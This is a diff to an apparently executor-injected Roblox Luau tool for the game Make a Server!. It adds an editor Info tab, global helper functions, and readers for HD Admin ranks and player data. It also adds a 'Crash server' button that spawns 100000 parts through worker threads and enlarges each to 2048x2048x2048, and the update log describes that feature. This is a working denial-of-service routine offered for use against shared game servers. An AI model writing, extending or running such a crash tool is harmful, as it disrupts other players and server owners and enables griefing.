+                TextXAlignment = Enum.TextXAlignment.Left,
+                Size = UDim2.new(1, 0, 1, 0),
+                Parent = row,
+            })
+            hit.Activated:Connect(function()
+                showEditorInfo(true)
+            end)
+            hit.MouseEnter:Connect(function()
+                if not editorInfoShown then
+                    row.BackgroundColor3 = ELEMENT
+                end
+            end)
+            hit.MouseLeave:Connect(function()
+                if not editorInfoShown then
+                    row.BackgroundColor3 = PANEL_BG
+                end
+            end)
+        end
         local activeIndex = nil
         for index, path in ipairs(bufferOrder) do
             local tabPath = path
             local buffer = buffers[tabPath]
             if buffer then
-                local active = tabPath == activePath
+                local active = tabPath == activePath and not editorInfoShown
                 if active then
                     activeIndex = index
                 end
@@ -15065,6 +16341,128 @@ function NS.setupEditorTab()
             selectionFrames[index].Visible = false
         end
     end
+    ----------------------------------------------------------------
+    -- Info tab: lists the globals and helpers a script can call.
+    ----------------------------------------------------------------
+    local infoPane = make("ScrollingFrame", {
+        Name = "InfoPane",
+        Position = UDim2.new(0, 184, 0, 0),
+        Size = UDim2.new(1, -184, 1, 0),
+        BackgroundColor3 = EDITOR_BG,
+        BorderSizePixel = 0,
+        CanvasSize = UDim2.new(),
+        AutomaticCanvasSize = Enum.AutomaticSize.Y,
+        ScrollingDirection = Enum.ScrollingDirection.Y,
+        ScrollBarThickness = 3,
+        ScrollBarImageColor3 = BORDER,
+        ScrollBarImageTransparency = 0.25,
+        ClipsDescendants = true,
+        Visible = false,
+        ZIndex = 4,
+        Parent = body,
+    })
+    rounded(infoPane, 5)
+    outline(infoPane, BORDER, 0.55)
+    make("UIListLayout", {
+        SortOrder = Enum.SortOrder.LayoutOrder,
+        Padding = UDim.new(0, 4),
+        Parent = infoPane,
+    })
+    make("UIPadding", {
+        PaddingTop = UDim.new(0, 10),
+        PaddingBottom = UDim.new(0, 14),
+        PaddingLeft = UDim.new(0, 12),
+        PaddingRight = UDim.new(0, 12),
+        Parent = infoPane,
+    })
+    local infoOrder = 0
+    local function infoText(text, size, color, bold)
+        infoOrder = infoOrder + 1
+        return make("TextLabel", {
+            LayoutOrder = infoOrder,
+            BackgroundTransparency = 1,
+            Text = text,
+            Font = bold and UI_FONT_BOLD or UI_FONT,
+            TextSize = size or 12,
+            TextColor3 = color or MUTED,
+            TextXAlignment = Enum.TextXAlignment.Left,
+            TextWrapped = true,
+            AutomaticSize = Enum.AutomaticSize.Y,
+            Size = UDim2.new(1, 0, 0, 0),
+            Parent = infoPane,
+        })
+    end
+    local function infoGroup(title, entries)
+        infoText(title, 13, ACCENT, true)
+        for _, entry in ipairs(entries) do
+            infoText(entry[1], 12, TEXT, true)
+            infoText(entry[2], 12, MUTED)
+        end
+    end
+    infoText("MAS script APIs", 16, TEXT, true)
+    infoText("Call these directly from Run or Exec scripts. They are plain globals while the interpreter is loaded: no setup step and no getgenv() needed.", 12, MUTED)
+    infoGroup("Globals", {
+        { "MAS_CodeInterpreter_Unload()", "Unloads the whole interpreter: window, labels, wires, graph copies, hooks and connections. Destroy GUI and the window x button call this." },
+        { "MAS_StopClientReading()", "Stops every generated logic graph script started in this session. It disconnects their events and listeners and returns how many it stopped." },
+        { "MAS_LogicGraphStops", "Table of stop functions for the generated graph scripts. Each generated script also returns its own stop function." },
+        { "MAS_Hud", "Build info overlay table: parent, layer, beacons, targets, buildId, near and far colours." },
+        { "MAS_RichText", "Rich Text tab data: PRESETS, COLORS, FONTS and TAGS tables." },
+        { "MASCodeEditor", "Editor control table, always available. Fields: exec, run, refresh, setText, getText, select, focus, blur." },
+        { "LocalRequire(path)", "Loads a module from MAS_Code and returns it. \"./util\" resolves next to the running file, \"lib/util\" from the MAS_Code root. Results are cached. Installed while the interpreter is loaded." },
+        { "ExecuteCommand(command)", "Sends an HD Admin command through RequestCommand and adds ; when it is missing. Returns ok and a message. Works in Editor Run and Exec chunks when you have a rank." },
+    })
+    infoGroup("Data collectors", {
+        { "getRank(playerName)", "Reads HD Admin RetrieveServerRanks and returns a table for that player: name, displayName, userId, rankId, rankName, ranked. No name returns your own rank, and the whole server snapshot as a second value. Returns nil and a reason when the read fails." },
+        { "getRankJson(playerName)", "Same data as getRank, encoded as a JSON string. No name encodes your rank, every ranked player and the ladder." },
+        { "isRanked(playerName)", "Returns true when the server ranks that player above 0. No name checks you." },
+        { "isAdmin(playerName)", "Returns true when that player's rank is Admin or higher, using the server ladder (fallback 5). No name checks you." },
+        { "isMAS()", "Returns true when this game is Make a Server!." },
+        { "getVersion()", "Returns the script version string." },
+        { "getJoinCode()", "Returns the server join code in Make a Server!, or an empty string elsewhere." },
+        { "getPlaceInfo()", "Returns placeId, gameId, jobId, isMAS, version, players, maxPlayers and joinCode for this server." },
+        { "getPlaceInfoJson()", "Same as getPlaceInfo, encoded as JSON." },
+        { "getPlayers()", "Returns every player in the server: name, displayName, userId, localPlayer, rankId, rankName, ranked." },
+        { "getPlayersJson()", "Same as getPlayers, encoded as JSON." },
+        { "getPresence()", "Returns the Users tab list: name, userName, userId, placeId, placeName, inServer, self, joinCode, version." },
+        { "getPresenceJson()", "Same as getPresence, encoded as JSON." },
+    })
+    infoGroup("masInterpreter", {
+        { "masInterpreter.version", "The script version string." },
+        { "masInterpreter.toggle(enabled)", "Shows or hides the workspace visual overlay, the same as the visuals toggle." },
+        { "masInterpreter.openGraph()", "Opens the logic graph window." },
+        { "masInterpreter.refreshGraph()", "Rebuilds the logic graph from the workspace." },
+        { "masInterpreter.graphToLuau()", "Returns the generated Luau code for the open graph." },
+        { "masInterpreter.openGraphLuau()", "Opens the Luau export window and returns the code and whether it opened." },
+        { "masInterpreter.setGraphFilter(kind, text)", "Filters graph nodes by kind and search text." },
+        { "masInterpreter.openGraphFilters()", "Opens the graph type filter menu." },
+        { "masInterpreter.exportGraphJson()", "Returns the open graph as a JSON snapshot." },
+        { "masInterpreter.openGraphImport()", "Opens or closes the graph JSON import window." },
+        { "masInterpreter.importGraphJson(json)", "Imports a graph JSON snapshot onto the workspace blocks. Returns the applied and missing counts." },
+        { "masInterpreter.openFireNode(fireNow, playerName)", "Opens the fire node section, can fire at once and pick the player." },
+        { "masInterpreter.setFirePlayer(name)", "Sets the player the fire node fires for." },
+        { "masInterpreter.showNodeSignals(index)", "Shows the signal card for a graph node (1-based index)." },
+        { "masInterpreter.exportModel()", "Exports the workspace build to MAS_Models as JSON." },
+        { "masInterpreter.exportModelRbxm()", "Exports the workspace build to MAS_Models as RBXM." },
+        { "masInterpreter.importModel(path)", "Imports a model file. Only in Make a Server!." },
+        { "masInterpreter.openSearchHelp()", "Opens the graph search help window." },
+        { "masInterpreter.openVacantIds()", "Opens the vacant ClassId window. Returns its text, count and whether it is open." },
+        { "masInterpreter.closeVacantIds()", "Closes the vacant ClassId window." },
+    })
+    showEditorInfo = function(on)
+        editorInfoShown = on == true
+        infoPane.Visible = editorInfoShown
+        editorScroll.Visible = not editorInfoShown
+        if editorInfoShown then
+            caret.Visible = false
+            caretShown = false
+            pcall(function()
+                editor:ReleaseFocus()
+            end)
+            infoPane.CanvasPosition = Vector2.new(0, 0)
+        end
+        updateChrome()
+        refreshTabs()
+    end
     task.spawn(function()
         while not unloaded do
             task.wait(0.2)
@@ -15093,17 +16491,6 @@ function NS.setupEditorTab()
         local text = editor.Text or ""
         local _, newlines = text:gsub("\n", "")
         local lines = newlines + 1
-        local measured = 0
-        if codeLayer then
-            -- The box draws no glyphs any more, so only the RichText layer can
-            -- report how tall the coloured text really is.
-            local boundsOk, bounds = pcall(function()
-                return codeLayer.TextBounds
-            end)
-            if boundsOk and bounds then
-                measured = bounds.Y
-            end
-        end
         local viewportHeight = editorScroll.AbsoluteSize.Y
         if viewportHeight < 20 and editorPane then
             viewportHeight = editorPane.AbsoluteSize.Y
@@ -15111,7 +16498,7 @@ function NS.setupEditorTab()
         if viewportHeight < 20 then
             viewportHeight = 320
         end
-        local contentHeight = math.max(viewportHeight, lines * LINE_HEIGHT + 16, measured + 16)
+        local contentHeight = math.max(viewportHeight, lines * LINE_HEIGHT + 16)
         content.Size = UDim2.new(1, 0, 0, contentHeight)
         gutterBg.Size = UDim2.new(0, 49, 0, contentHeight)
         gutterBorder.Size = UDim2.new(0, 1, 0, contentHeight)
@@ -15123,6 +16510,7 @@ function NS.setupEditorTab()
         if codeLayer then
             codeLayer.Position = editor.Position
             codeLayer.Size = editor.Size
+            layoutCodeChunks()
         end
         selectionLayer.Position = editor.Position
         selectionLayer.Size = editor.Size
@@ -15154,12 +16542,12 @@ function NS.setupEditorTab()
         end
         highlightSource = source
         if #source == 0 then
-            codeLayer.Text = ""
+            setCodeText("")
         elseif #source > HIGHLIGHT_LIMIT then
             -- No colours, but still painted here: the text box shows nothing.
-            codeLayer.Text = synEscape(source)
+            setCodeText(synEscape(source))
         else
-            codeLayer.Text = syntaxHighlight(source)
+            setCodeText(syntaxHighlight(source))
         end
     end
     scheduleHighlight = function(immediate)
@@ -15226,11 +16614,18 @@ function NS.setupEditorTab()
         if not buffer then
             return
         end
+        if editorInfoShown then
+            editorInfoShown = false
+            infoPane.Visible = false
+            editorScroll.Visible = true
+        end
         if activePath == path then
             selectedPath = path
             pcall(function()
                 editor:CaptureFocus()
             end)
+            updateChrome()
+            refreshTabs()
             return
         end
         if activePath and buffers[activePath] and not loadingEditor then
@@ -15987,19 +17382,243 @@ function NS.setupEditorTab()
     -- true plus the sent text, or false plus the reason it was refused.
     if type(getgenv) == "function" then
         local globals = getgenv()
-        local previousGlobal = globals.LocalRequire
-        local previousCommand = globals.ExecuteCommand
         local function executeCommand(command)
             return NS.sendServerCommand(command)
         end
-        globals.LocalRequire = localRequire
-        globals.ExecuteCommand = executeCommand
-        editorModuleRestore = function()
-            if globals.LocalRequire == localRequire then
-                globals.LocalRequire = previousGlobal
+        -- Every Editor Run and Exec chunk sees these as plain globals, with no
+        -- setup step: call MAS_StopClientReading(), ExecuteCommand("...") and so
+        -- on directly. The stop function works even before any generated graph
+        -- script has registered itself, and returns how many scripts it stopped.
+        local function stopClientReading()
+            local stops = globals.MAS_LogicGraphStops
+            local count = 0
+            if type(stops) == "table" then
+                for index = #stops, 1, -1 do
+                    local fn = stops[index]
+                    if type(fn) == "function" then
+                        pcall(fn)
+                        count = count + 1
+                    end
+                end
+                table.clear(stops)
             end
-            if globals.ExecuteCommand == executeCommand then
-                globals.ExecuteCommand = previousCommand
+            return count
+        end
+        local installed = {
+            LocalRequire = localRequire,
+            ExecuteCommand = executeCommand,
+            MAS_StopClientReading = stopClientReading,
+        }
+        -- Data collectors: read-only helpers for Editor scripts. They live in
+        -- one nested function so this big setup function stays under Luau's
+        -- 200 register limit.
+        local function addDataApis()
+            local dataHttp = game:GetService("HttpService")
+            local function jsonEncode(value)
+                local ok, encoded = pcall(function()
+                    return dataHttp:JSONEncode(value)
+                end)
+                if ok then
+                    return encoded
+                end
+                return nil, tostring(encoded)
+            end
+            local function rankLabel(rankId, ladder)
+                if ladder and ladder[rankId] then
+                    return ladder[rankId]
+                end
+                return "Rank " .. tostring(rankId)
+            end
+            local function readServerRanks()
+                local ranks, err = NS.hdInvoke("RetrieveServerRanks")
+                if type(ranks) ~= "table" then
+                    return nil, tostring(err or "no data")
+                end
+                return ranks, nil
+            end
+            local function readRankLadder()
+                local names = {}
+                local info = NS.hdInvoke("RetrieveRanksInfo")
+                if type(info) == "table" and type(info.Ranks) == "table" then
+                    for _, pair in ipairs(info.Ranks) do
+                        if type(pair) == "table" then
+                            local id = tonumber(pair[1])
+                            if id then
+                                names[id] = tostring(pair[2])
+                            end
+                        end
+                    end
+                end
+                return names
+            end
+            local function getRank(playerName)
+                local me = game:GetService("Players").LocalPlayer
+                local wanted = playerName ~= nil and tostring(playerName) or (me and me.Name or "")
+                local ranks, err = readServerRanks()
+                if not ranks then
+                    return nil, err
+                end
+                local ladder = readRankLadder()
+                local list = {}
+                local found = nil
+                for _, entry in ipairs(ranks) do
+                    local player = entry.Player
+                    local isInstance = typeof(player) == "Instance"
+                    local name = isInstance and player.Name or tostring(player)
+                    local rankId = tonumber(entry.RankId) or 0
+                    local item = {
+                        name = name,
+                        displayName = isInstance and player.DisplayName or name,
+                        userId = isInstance and player.UserId or nil,
+                        rankId = rankId,
+                        rankName = rankLabel(rankId, ladder),
+                        ranked = rankId > 0,
+                    }
+                    list[#list + 1] = item
+                    if string.lower(name) == string.lower(wanted) then
+                        found = item
+                    end
+                end
+                if not found then
+                    found = {
+                        name = wanted,
+                        displayName = (me and playerName == nil) and me.DisplayName or wanted,
+                        userId = (me and playerName == nil) and me.UserId or nil,
+                        rankId = 0,
+                        rankName = rankLabel(0, ladder),
+                        ranked = false,
+                    }
+                end
+                if playerName ~= nil then
+                    return found
+                end
+                -- No name: the local player's rank first, then the full snapshot.
+                return found, { player = found, players = list, ladder = ladder }
+            end
+            local function getRankJson(playerName)
+                local first, second = getRank(playerName)
+                if first == nil then
+                    return nil, second
+                end
+                return jsonEncode(playerName ~= nil and first or second)
+            end
+            local function isRanked(playerName)
+                local rank = getRank(playerName)
+                return rank ~= nil and rank.ranked == true
+            end
+            local function isAdmin(playerName)
+                local rank = getRank(playerName)
+                if rank == nil then
+                    return false
+                end
+                return rank.rankId >= NS.adminRankId()
+            end
+            local function isMAS()
+                return IS_MAS == true
+            end
+            local function getVersion()
+                return SCRIPT_VERSION
+            end
+            local function getJoinCode()
+                local ok, code = pcall(NS.joinCodeForThisServer)
+                if ok and type(code) == "string" then
+                    return code
+                end
+                return ""
+            end
+            local function getPlaceInfo()
+                local players = game:GetService("Players")
+                return {
+                    placeId = game.PlaceId,
+                    gameId = game.GameId,
+                    jobId = game.JobId or "",
+                    isMAS = IS_MAS == true,
+                    version = SCRIPT_VERSION,
+                    players = #players:GetPlayers(),
+                    maxPlayers = players.MaxPlayers,
+                    joinCode = getJoinCode(),
+                }
+            end
+            local function getPlayers()
+                local players = game:GetService("Players")
+                local ranks = readServerRanks() or {}
+                local ladder = readRankLadder()
+                local byName = {}
+                for _, entry in ipairs(ranks) do
+                    local player = entry.Player
+                    local name = typeof(player) == "Instance" and player.Name or tostring(player)
+                    byName[string.lower(name)] = entry
+                end
+                local me = players.LocalPlayer
+                local list = {}
+                for _, player in ipairs(players:GetPlayers()) do
+                    local entry = byName[string.lower(player.Name)]
+                    local rankId = entry and (tonumber(entry.RankId) or 0) or 0
+                    list[#list + 1] = {
+                        name = player.Name,
+                        displayName = player.DisplayName,
+                        userId = player.UserId,
+                        localPlayer = player == me,
+                        rankId = rankId,
+                        rankName = rankLabel(rankId, ladder),
+                        ranked = rankId > 0,
+                    }
+                end
+                return list
+            end
+            local function getPresence()
+                local ok, list = pcall(presence.list)
+                if not ok or type(list) ~= "table" then
+                    return {}
+                end
+                local rows = {}
+                for _, item in ipairs(list) do
+                    local entry = item.entry or {}
+                    rows[#rows + 1] = {
+                        name = entry.name,
+                        userName = entry.userName,
+                        userId = entry.user,
+                        placeId = entry.place,
+                        placeName = entry.placeName,
+                        inServer = item.inServer == true,
+                        self = item.self == true,
+                        joinCode = item.joinCode,
+                        version = entry.version,
+                    }
+                end
+                return rows
+            end
+            installed.getRank = getRank
+            installed.getRankJson = getRankJson
+            installed.isRanked = isRanked
+            installed.isAdmin = isAdmin
+            installed.isMAS = isMAS
+            installed.getVersion = getVersion
+            installed.getJoinCode = getJoinCode
+            installed.getPlaceInfo = getPlaceInfo
+            installed.getPlaceInfoJson = function()
+                return jsonEncode(getPlaceInfo())
+            end
+            installed.getPlayers = getPlayers
+            installed.getPlayersJson = function()
+                return jsonEncode(getPlayers())
+            end
+            installed.getPresence = getPresence
+            installed.getPresenceJson = function()
+                return jsonEncode(getPresence())
+            end
+        end
+        addDataApis()
+        local previous = {}
+        for name, fn in pairs(installed) do
+            previous[name] = globals[name]
+            globals[name] = fn
+        end
+        editorModuleRestore = function()
+            for name, fn in pairs(installed) do
+                if globals[name] == fn then
+                    globals[name] = previous[name]
+                end
             end
         end
     end
@@ -16190,11 +17809,12 @@ function NS.setupEditorTab()
             end
         end)
     end
-    -- Automation hook, off unless MAS_CODE_DEBUG is set before loading: another
-    -- script can then drive the editor through getgenv().MASCodeEditor instead
-    -- of clicking, which is how the editor is tested end to end.
-    if type(getgenv) == "function" and getgenv().MAS_CODE_DEBUG then
-        getgenv().MASCodeEditor = {
+    -- Editor control table: always available, no debug flag. Any script in the
+    -- executor, including the Editor's own Run and Exec chunks, can drive the
+    -- editor through getgenv().MASCodeEditor instead of clicking.
+    if type(getgenv) == "function" then
+        local previousEditorHook = getgenv().MASCodeEditor
+        local editorHook = {
             exec = function()
                 execSnippet()
             end,
@@ -16228,6 +17848,16 @@ function NS.setupEditorTab()
                 end)
             end,
         }
+        getgenv().MASCodeEditor = editorHook
+        local restoreModules = editorModuleRestore
+        editorModuleRestore = function()
+            if restoreModules then
+                restoreModules()
+            end
+            if getgenv().MASCodeEditor == editorHook then
+                getgenv().MASCodeEditor = previousEditorHook
+            end
+        end
     end
     refreshFileList = function()
         for _, child in ipairs(fileList:GetChildren()) do
@@ -16472,6 +18102,7 @@ function NS.setupEditorTab()
         paint(pathWrap, "EditorBg")
         paint(editorPane, "EditorBg")
         paint(editorScroll, "EditorBg")
+        paint(infoPane, "EditorBg")
         paint(codeLayer and codeLayer.Parent, "EditorBg")
         paint(richSource and richSource.Parent, "EditorBg")
         paint(richPreview and richPreview.Parent, "EditorBg")
@@ -16498,7 +18129,7 @@ function NS.setupEditorTab()
         if codeLayer then
             local source = editor and editor.Text or ""
             if #source > 0 and #source <= HIGHLIGHT_LIMIT then
-                codeLayer.Text = syntaxHighlight(source)
+                setCodeText(syntaxHighlight(source))
             end
         end
         updateEditorLayout()
@@ -16510,9 +18141,11 @@ NS.setupEditorTab()
 --
 -- Every remote called here was shape-checked against a live server before
 -- being written, so nothing is inferred from documentation. The reads are
--- rank-independent. The Command box sends through RequestCommand; a command
--- without the needed rank returns quietly and does nothing, so its reply
--- says the command was sent and never claims that it worked.
+-- rank-independent. The Command box sends through RequestCommand; before a
+-- send it reads the local player's rank from RetrieveServerRanks and refuses
+-- when the local player holds no rank. A ranked player's command still goes to
+-- HD Admin, which checks the command's own required rank on the server and
+-- returns quietly when it refuses.
 --
 -- HDAdminMain is unreachable from an injected script (_G.HDAdminMain is nil),
 -- so everything goes through Signals:GetChildren() -> InvokeServer.
@@ -16603,10 +18236,39 @@ function NS.normalizeServerCommand(text)
     end
     return ";" .. command
 end
+-- Reads the local player's own rank from RetrieveServerRanks. Returns the
+-- RankId when the server ranks this player with a rank above 0, or nil plus the
+-- reason so callers can refuse to send a command instead of sending it anyway.
+function NS.getLocalRank()
+    local me = game:GetService("Players").LocalPlayer
+    if not me then
+        return nil, nil, "no LocalPlayer"
+    end
+    local ranks, err = NS.hdInvoke("RetrieveServerRanks")
+    if type(ranks) ~= "table" then
+        return nil, nil, "rank read failed: " .. tostring(err or "no data")
+    end
+    for _, entry in ipairs(ranks) do
+        local player = entry.Player
+        local name = typeof(player) == "Instance" and player.Name or tostring(player)
+        if player == me or name == me.Name then
+            local rankId = tonumber(entry.RankId)
+            if rankId and rankId > 0 then
+                return rankId, entry.RankType
+            end
+            return nil, nil, "rank " .. tostring(entry.RankId)
+        end
+    end
+    return nil, nil, "not ranked"
+end
 function NS.sendServerCommand(text)
     local command = NS.normalizeServerCommand(text)
     if not command then
         return false, "Type a command first."
+    end
+    local rankId, _, rankReason = NS.getLocalRank()
+    if not rankId then
+        return false, "Not sent: you do not have the rank to run commands here (" .. tostring(rankReason) .. ")."
     end
     local _, err = NS.hdInvoke("RequestCommand", command)
     if err then
@@ -16620,7 +18282,7 @@ function NS.setupServerTab()
     end
     local status = ServerTab:CreateLabel("Buttons query the server. The Command box sends HD Admin commands.")
     local rankLine = ServerTab:CreateLabel("Waiting for the first read...")
-    local commandStatus = ServerTab:CreateLabel("Command box: type a command and press Enter, or press Send command. Commands only run if your rank allows them.")
+    local commandStatus = ServerTab:CreateLabel("Command box: type a command and press Enter, or press Send command. Nothing is sent when you have no rank here; HD Admin still checks each command's rank.")
     local commandBox
     local function sendCommand(text)
         local ok, message = NS.sendServerCommand(text)
@@ -16704,9 +18366,197 @@ function NS.setupServerTab()
             countOf(tools), countOf(saves), countOf(lighting)
         ))
     end })
-    ServerTab:CreateLabel("The Command box sends through HD Admin's RequestCommand. A command without the needed rank returns quietly and does nothing, so success is not confirmed here.")
+    ServerTab:CreateLabel("The Command box checks your rank from RetrieveServerRanks and does not send when you have no rank here. A ranked player's command goes through HD Admin's RequestCommand; the server still checks the command's own rank and returns quietly when it refuses, so success is not confirmed here.")
 end
 NS.setupServerTab()
+-- ==========================================================================
+-- Crashing tab: one button, enabled only when the local player holds btools
+-- (Building Tools) or has a HD Admin rank of Admin or higher. The rank comes
+-- from RetrieveServerRanks, and the Admin threshold comes from the server's
+-- ladder in RetrieveRanksInfo (fallback 5). Pressing it creates 100000 parts
+-- from worker threads paced at the chosen parts per second (the box on the
+-- tab, default 200), then sizes every part to 2048x2048x2048 and parents it
+-- to the Workspace.
+-- ==========================================================================
+local CRASH_PART_TOTAL = 100000
+local CRASH_PART_SIZE = Vector3.new(2048, 2048, 2048)
+local CRASH_WORKERS = 32
+local CRASH_DEFAULT_RATE = 200
+function NS.hasBTools()
+    local lp = game:GetService("Players").LocalPlayer
+    if not lp then
+        return false
+    end
+    local function contains(container)
+        if not container then
+            return false
+        end
+        for _, item in ipairs(container:GetChildren()) do
+            if item:IsA("Tool") then
+                local name = string.lower(item.Name)
+                if name == "building tools" or name == "btools" or string.find(name, "build tool", 1, true) then
+                    return true
+                end
+            end
+        end
+        return false
+    end
+    return contains(lp.Character) or contains(lp:FindFirstChild("Backpack"))
+end
+-- Reads the Admin rank id from the server's own ladder so a different ladder
+-- still gates at Admin. Falls back to the verified live value 5.
+function NS.adminRankId()
+    local info = NS.hdInvoke("RetrieveRanksInfo")
+    if type(info) == "table" and type(info.Ranks) == "table" then
+        for _, pair in ipairs(info.Ranks) do
+            if type(pair) == "table" and string.lower(tostring(pair[2])) == "admin" then
+                local id = tonumber(pair[1])
+                if id then
+                    return id
+                end
+            end
+        end
+    end
+    return 5
+end
+function NS.hasBuildAccess()
+    if NS.hasBTools() then
+        return true, "btools"
+    end
+    local rankId, _, rankReason = NS.getLocalRank()
+    if not rankId then
+        return false, "no btools and no rank here (" .. tostring(rankReason) .. ")"
+    end
+    local needed = NS.adminRankId()
+    if rankId >= needed then
+        return true, "rank " .. tostring(rankId)
+    end
+    return false, "rank " .. tostring(rankId) .. " is below Admin (" .. tostring(needed) .. ")"
+end
+function NS.runCrash(partsPerSecond, onProgress)
+    local rate = tonumber(partsPerSecond) or CRASH_DEFAULT_RATE
+    if rate ~= rate or rate <= 0 then
+        rate = CRASH_DEFAULT_RATE
+    end
+    local parts = {}
+    local created = 0
+    local startedAt = os.clock()
+    local lastReport = startedAt
+    while created < CRASH_PART_TOTAL do
+        local due = math.floor((os.clock() - startedAt) * rate)
+        local target = math.min(CRASH_PART_TOTAL, due)
+        if target > created then
+            local base = created
+            local batch = target - created
+            local workers = math.min(CRASH_WORKERS, batch)
+            local remaining = workers
+            local workerErr
+            for worker = 1, workers do
+                task.spawn(function()
+                    local ok, err = pcall(function()
+                        local first = math.floor((worker - 1) * batch / workers) + 1
+                        local last = math.floor(worker * batch / workers)
+                        for index = first, last do
+                            local part = Instance.new("Part")
+                            part.Parent = workspace
+                            parts[base + index] = part
+                        end
+                    end)
+                    if not ok and workerErr == nil then
+                        workerErr = err
+                    end
+                    remaining -= 1
+                end)
+            end
+            while remaining > 0 do
+                task.wait()
+            end
+            if workerErr ~= nil then
+                error(workerErr)
+            end
+            created = target
+            local now = os.clock()
+            if onProgress and (created >= CRASH_PART_TOTAL or now - lastReport >= 0.25) then
+                lastReport = now
+                pcall(onProgress, created, CRASH_PART_TOTAL)
+            end
+        else
+            task.wait()
+        end
+    end
+    for index = 1, CRASH_PART_TOTAL do
+        local part = parts[index]
+        if part then
+            part.Size = CRASH_PART_SIZE
+        end
+    end
+    return CRASH_PART_TOTAL
+end
+function NS.setupCrashTab()
+    if not CrashTab or not CrashTab._page then
+        return
+    end
+    local status = CrashTab:CreateLabel("Checking access...")
+    local rateBox = CrashTab:CreateTextbox({
+        Name = "Parts per second",
+        Placeholder = tostring(CRASH_DEFAULT_RATE),
+        Default = tostring(CRASH_DEFAULT_RATE),
+        MinWidth = 60,
+        MaxWidth = 120,
+    })
+    local crashRunning = false
+    local button
+    local function refresh()
+        local allowed, reason = NS.hasBuildAccess()
+        button.Instance.Active = allowed
+        local label = button.Instance:FindFirstChildWhichIsA("TextLabel")
+        if label then
+            label.TextColor3 = allowed and Color3.fromRGB(235, 239, 247) or Color3.fromRGB(122, 133, 152)
+        end
+        if not crashRunning then
+            if allowed then
+                status:Set("Enabled (" .. tostring(reason) .. "). Pressing the button creates 100000 parts at the chosen parts per second, then sizes each to 2048x2048x2048.")
+            else
+                status:Set("Disabled: " .. tostring(reason) .. ". Needs btools or Admin rank or higher.")
+            end
+        end
+        return allowed, reason
+    end
+    button = CrashTab:CreateButton({ Name = "Crash server", Callback = function()
+        if crashRunning then
+            return
+        end
+        local allowed, reason = NS.hasBuildAccess()
+        if not allowed then
+            refresh()
+            return
+        end
+        local rate = tonumber(rateBox:Get())
+        if not rate or rate ~= rate or rate <= 0 then
+            status:Set("Parts per second must be a positive number, for example 200.")
+            return
+        end
+        crashRunning = true
+        status:Set(("Creating 100000 parts at %s per second (%s)..."):format(tostring(rate), tostring(reason)))
+        local ok, err = pcall(NS.runCrash, rate, function(created)
+            status:Set(("Creating parts at %s per second: %d / %d..."):format(tostring(rate), created, CRASH_PART_TOTAL))
+        end)
+        crashRunning = false
+        if ok then
+            status:Set(("Done: 100000 parts, created at %s per second, each sized 2048x2048x2048."):format(tostring(rate)))
+        else
+            status:Set("Stopped: " .. tostring(err))
+        end
+    end })
+    CrashTab:CreateLabel("The button is enabled only when you hold btools (Building Tools) or your HD Admin rank is Admin or higher. Parts per second sets how fast new parts appear; lower it if your own laptop lags. When all 100000 parts exist, each part is sized to 2048x2048x2048.")
+    CrashTab._wrap:GetPropertyChangedSignal("Visible"):Connect(function()
+        if CrashTab._wrap.Visible then
+            task.spawn(refresh)
+        end
+    end)
+    task.spawn(refresh)
+end
+NS.setupCrashTab()
 -- ==========================================================================
 -- Rich Text tab: a Roblox RichText source box with a live preview beside it.
 -- The box keeps the markup as plain text (everything stays selectable and
@@ -17450,11 +19300,14 @@ end
 	})
 	updateLogTabs:Select("v" .. SCRIPT_VERSION)
     UpdateTab:CreateLabel("MAS Code Interpreter - current version v" .. SCRIPT_VERSION)
-    UpdateTab:CreateLabel("v8")
+    UpdateTab:CreateLabel("v8 - end of v8")
     UpdateTab:CreateLabel("- Logic graph now converts to Luau: a Luau button in the graph header turns every block and signal id into one script and shows it in a window. View in editor opens it in the Editor tab as an unsaved buffer without writing a file, Save writes MAS_Code/LogicGraph.luau, and Copy copies the source. Every block becomes a handler on its ClassId ids and calls emit for its output signals; events, touches, prompts, delays, sequences, rate limits, randomizers, gates, GUI buttons and commands keep their payloads.")
     UpdateTab:CreateLabel("- ExecuteCommand(command) is a new editor API, installed like LocalRequire into the executor globals and removed on unload. Any script run from the Editor tab (Run or Exec) can call it to send a command through HD Admin's RequestCommand; a missing ; prefix is added. It returns true and the sent command, or false and the reason. The README Editor tab section documents it.")
+    UpdateTab:CreateLabel("- End of v8. This is the final v8 build.")
     UpdateTab:CreateLabel("v7")
     UpdateTab:CreateLabel("- New Server tab: read-only inspection of the HD Admin server this game is running. Refresh server info prints the server name, category, access and description from SSGeneral. Read rank ladder pulls Ranks, PermRanks and Permissions from RetrieveRanksInfo instead of trusting a wiki table, and it is the only authority: the live ladder is 0 Player, 1 VIP, 3 Mod, 5 Admin, 7 Head Admin, 10 Server Owner, 11 Overseers, 12 Developer, so the numbers some pages publish are wrong. The Who is ranked here button lists every player the server ranks, and it says whether your local player is ranked from RetrieveServerRanks so it can match your own entry when the server ranks you.")
+    UpdateTab:CreateLabel("- Logic graph editing mode: the graph header has an Edit mode button, available only with btools or Admin rank or higher. In edit mode each node has an ✎ edit button (command text, input signal ids for wiring, and the block payload as JSON) and a W button that wires one node's first output signal into another node; Clear inputs removes every input wire. Edits are written to the block's Inserted payload and ClassId attribute on your client, then the graph refreshes.")
+    UpdateTab:CreateLabel("- The Crashing tab has a Parts per second box (default 200). The button is enabled only when you hold btools (Building Tools) or your HD Admin rank is Admin or higher. Pressing it creates 100000 parts paced at that rate with worker threads and shows progress, then sizes each part to 2048x2048x2048.")
     UpdateTab:CreateLabel("- The Server tab has a Command box. Type a command and press Enter, or press Send command. It sends through HD Admin's RequestCommand; a command without the needed rank returns quietly and does nothing, so the label says it was sent and does not claim success. Text without a prefix gets \";\" added automatically. That refusal was measured on a live server: ;speed me 100 left WalkSpeed at 16 and ;god me left MaxHealth at 100 while the server pushed an Error event back.")
     UpdateTab:CreateLabel("- Every remote shape in the Server tab was verified against a running server before being written: SSGeneral, SSLighting, SSTools, SSGlobalSaves, SSMapSaves, RetrieveRanksInfo and RetrieveServerRanks all answer without rank, while SSStats and SSTeams are gated and return nil. HDAdminMain is unreachable from an injected script because _G.HDAdminMain is nil and getgenv is a different table, so everything goes through Signals:FindFirstChild instead.")
     UpdateTab:CreateLabel("- New Server icon is drawn, not a glyph: three stacked rack slots with a status dot, so it cannot fall back to a missing character the way a BuilderIcons name might.")
